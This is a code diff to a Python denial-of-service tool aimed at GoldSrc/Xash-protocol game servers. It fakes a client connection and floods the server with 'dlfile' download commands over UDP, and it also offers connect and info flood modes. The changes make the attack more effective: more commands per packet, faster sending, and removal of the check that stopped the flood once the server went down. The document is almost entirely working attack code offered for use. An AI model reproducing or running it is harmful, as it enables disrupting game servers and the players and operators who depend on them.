@@ -1,4 +1,4 @@
-import socket, sys, os, time, threading, random, string, struct
+import socket, sys, os, time, threading, random, string, struct, hashlib
 
 C = {"0":"\033[30m","1":"\033[31m","2":"\033[32m","3":"\033[33m","4":"\033[34m","5":"\033[36m","6":"\033[35m","7":"\033[37m"}
 R, G, RD, Y = "\033[0m", "\033[92m", "\033[91m", "\033[93m"
@@ -12,11 +12,14 @@ def col(s):
             out += s[i]; i += 1
     return out + R
 
+def oob_send(sock, ip, port, s):
+    sock.sendto(b"\xff\xff\xff\xff" + s.encode("latin1") + b"\n", (ip, port))
+
 def q(ip, port, t=2.0):
     s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
     s.settimeout(t)
     try:
-        s.sendto(b"\xff\xff\xff\xffinfo 49\n", (ip, port))
+        oob_send(s, ip, port, "info 49")
         d, _ = s.recvfrom(8192)
     except:
         return None
@@ -39,41 +42,60 @@ def info(d, ip, port):
 def get_challenge(ip, port, timeout=2.0):
     s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
     s.settimeout(timeout)
-    try:
-        s.sendto(b"\xff\xff\xff\xffgetchallenge 49\n", (ip, port))
-        d, _ = s.recvfrom(8192)
-    except:
-        return None
-    finally:
-        s.close()
-    if d.startswith(b"\xff\xff\xff\xff"): d = d[4:]
-    txt = d.decode("latin-1", "replace").strip()
-    if txt.startswith("challenge "):
-        return int(txt.split()[1])
+    for _ in range(5):
+        try:
+            oob_send(s, ip, port, "getchallenge")
+            d, _ = s.recvfrom(4096)
+            if d[:4] == b"\xff\xff\xff\xff" and b"challenge" in d:
+                s.close()
+                val = int(d.split(b" ")[1].strip())
+                if val < 0:
+                    val = val & 0xFFFFFFFF
+                return val
+        except socket.timeout:
+            continue
+    s.close()
     return None
 
-def parse_protinfo(data):
-    if data.startswith(b"\xff\xff\xff\xff"): data = data[4:]
-    txt = data.decode("latin-1", "replace").strip()
+def connect(ip, port, challenge, nick="attacker", qport=27017, timeout=3.0):
+    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    s.settimeout(timeout)
+    uuid = hashlib.md5(b"reBash").hexdigest()
+    prot = f"\\uuid\\{uuid}\\qport\\{qport}\\ext\\1"
+    user = f"\\cl_nopred\\0\\cl_lw\\0\\cl_lc\\1\\_cl_autowepswitch\\0\\_vgui_menus\\0\\bottomcolor\\64\\cl_dlmax\\508\\cl_updaterate\\60\\model\\gordon\\rate\\25000\\topcolor\\128\\name\\{nick}"
+    connect_msg = f"\xff\xff\xff\xffconnect 49 {challenge} \"{prot}\" \"{user}\"".encode("latin1")
+
+    try:
+        s.sendto(connect_msg, (ip, port))
+        d, _ = s.recvfrom(4096)
+    except socket.timeout:
+        s.close()
+        return None
+
+    if b"client_connect" not in d and b"challenge" in d:
+        try:
+            chal_int = int(d.split(b" ")[1].strip())
+            connect_msg = f"\xff\xff\xff\xffconnect 49 {chal_int} \"{prot}\" \"{user}\"".encode("latin1")
+            s.sendto(connect_msg, (ip, port))
+            d, _ = s.recvfrom(4096)
+        except:
+            pass
+
+    if b"client_connect" not in d:
+        if d.startswith(b"\xff\xff\xff\xff"): d = d[4:]
+        txt = d.decode("latin-1", "replace").strip()
+        print(f"[debug] connect response: {txt[:200]}")
+        s.close()
+        return None
+
+    if d.startswith(b"\xff\xff\xff\xff"): d = d[4:]
+    txt = d.decode("latin-1", "replace").strip()
     if txt.startswith("client_connect "):
         txt = txt[15:]
     p = txt.split("\\")
-    return {p[i]: p[i+1] for i in range(1, len(p)-1, 2)}
-
-def connect(ip, port, challenge, timeout=3.0):
-    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-    s.settimeout(timeout)
-    protinfo = "\\ext\\0\\qport\\12345"
-    userinfo = "\\name\\test\\model\\gordon\\topcolor\\1\\bottomcolor\\1"
-    pkt = b"\xff\xff\xff\xffconnect 49 " + str(challenge).encode() + b" \"" + protinfo.encode() + b"\" \"" + userinfo.encode() + b"\"\n"
-    try:
-        s.sendto(pkt, (ip, port))
-        d, _ = s.recvfrom(8192)
-    except:
-        return None
-    finally:
-        s.close()
-    return parse_protinfo(d)
+    protinfo = {p[i]: p[i+1] for i in range(1, len(p)-1, 2)}
+    s.close()
+    return protinfo
 
 def build_attack_packet(sequence, qport, dlfile_cmds):
     parts = []
@@ -86,28 +108,31 @@ def build_attack_packet(sequence, qport, dlfile_cmds):
     return b"".join(parts)
 
 def dlfile_attack(ip, port, duration):
-    print(f"[*] getting challenge...")
+    print("[*] getting challenge...")
     challenge = get_challenge(ip, port)
     if challenge is None:
-        print(f"[-] challenge failed")
+        print("[-] challenge failed")
         return
     print(f"[+] challenge: {challenge}")
 
-    print(f"[*] connecting...")
-    protinfo = connect(ip, port, challenge)
+    nick = "".join(random.choice(string.ascii_letters + string.digits) for _ in range(8))
+
+    print("[*] connecting...")
+    protinfo = connect(ip, port, challenge, nick=nick)
     if not protinfo:
-        print(f"[-] connect failed")
+        print("[-] connect failed")
         return
 
-    print(f"[+] connected")
+    print("[+] connected")
 
-    resource = "models/player.mdl"
-    attack_cmds = [f"dlfile {resource}"] * 2000
+    resource = "models/gordon.mdl"
+    cmds_per_pkt = 150
+    attack_cmds = [f"dlfile {resource}"] * cmds_per_pkt
 
     s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
     s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
     sequence = 1
-    qport = 12345
+    qport = 27017
 
     stop = threading.Event()
     sent = 0
@@ -122,14 +147,10 @@ def dlfile_attack(ip, port, duration):
                 sequence += 1
             except:
                 pass
-            time.sleep(0.01)
+            time.sleep(0.005)
 
     def watcher():
         while not stop.is_set():
-            if q(ip, port, 1.0) is None:
-                print(f"[!] server down")
-                stop.set()
-                break
             time.sleep(1)
 
     print(f"[+] dlfile attack started for {duration}s")
@@ -164,7 +185,7 @@ info(q(ip, port), ip, port)
 if input(f"\n{G}[?] attack? (y/n): {R}").strip().lower() != "y":
     sys.exit(0)
 
-print(f"{Y}1{R} connect flood  {Y}2{R} info flood  {Y}3{R} dlfile exploit")
+print(f"{Y}1{R} connect flood(fixed by fwgs)  {Y}2{R} info flood  {Y}3{R} dlfile flood")
 mode = input(f"{G}[?] mode: {R}").strip() or "1"
 
 dur = int(input(f"{G}[*] time: {R}").strip() or "60")
